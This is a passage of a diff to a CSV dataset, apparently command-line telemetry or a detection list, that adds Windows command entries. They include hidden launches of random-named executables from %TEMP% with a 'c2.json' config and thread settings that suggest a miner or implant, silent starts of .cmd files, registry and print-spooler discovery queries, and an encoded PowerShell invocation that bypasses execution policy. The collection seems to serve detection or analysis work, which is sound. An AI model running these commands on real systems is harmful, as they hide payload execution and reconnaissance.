 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w94f85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa24cb.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa7756.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa7c85.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wa8e92.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -7319,17 +7331,22 @@ powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedComman
 "reg query ""HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"" & powershell -NoProfile -c ""$(Get-Item C:\\Windows\\System32\\ntoskrnl.exe).LastWriteTime.ToString(\""yyyy-MM-dd\"")""",discovery,1,1,2026-12-24,2026-12-24,canned
 "reg query ""HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"" /v RegisteredOwner > C:\Windows\Temp\o_x53ta9.txt 2>&1",discovery,1,1,2026-12-25,2026-12-25,canned
 "reg query ""HKLM\SOFTWARE\Policies\Microsoft\Windows NT\Printers\WPP"" > C:\Windows\Temp\n108ddd37.txt 2>&1",discovery,1,1,2026-12-25,2026-12-25,canned
+"reg query ""HKLM\SYSTEM\CurrentControlSet\Services\CLFS\Authentication"" /v Mode 2>&1",discovery,1,1,2026-12-26,2026-12-26,canned
 sc qc spooler > C:\Windows\Temp\n112bdc84.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
 sc query spooler > C:\Windows\Temp\na80ac7a8.txt 2>&1,other,1,1,2026-12-25,2026-12-25,canned
 "start """" /b ""%TEMP%\w00761.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\w03511.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w12a85.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w13dfd.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w1a806.cmd""",other,1,1,2026-12-27,2026-12-27,canned
+"start """" /b ""%TEMP%\w1e46c.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w222a1.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w24787.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w2625d.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w31dc3.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\w35696.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w36120.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w38092.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w42fae.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w4a619.cmd""",other,1,1,2026-12-23,2026-12-23,canned
 "start """" /b ""%TEMP%\w4f808.cmd""",other,1,1,2026-12-26,2026-12-26,canned
@@ -7346,6 +7363,8 @@ sc query spooler > C:\Windows\Temp\na80ac7a8.txt 2>&1,other,1,1,2026-12-25,2026-
 "start """" /b ""%TEMP%\w82d5a.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w867ad.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\w887a5.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\w8b201.cmd""",other,1,1,2026-12-26,2026-12-26,canned
+"start """" /b ""%TEMP%\wa24cb.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\wa7756.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\wa7c85.cmd""",other,1,1,2026-12-26,2026-12-26,canned
 "start """" /b ""%TEMP%\wa8e92.cmd""",other,1,1,2026-12-26,2026-12-26,canned
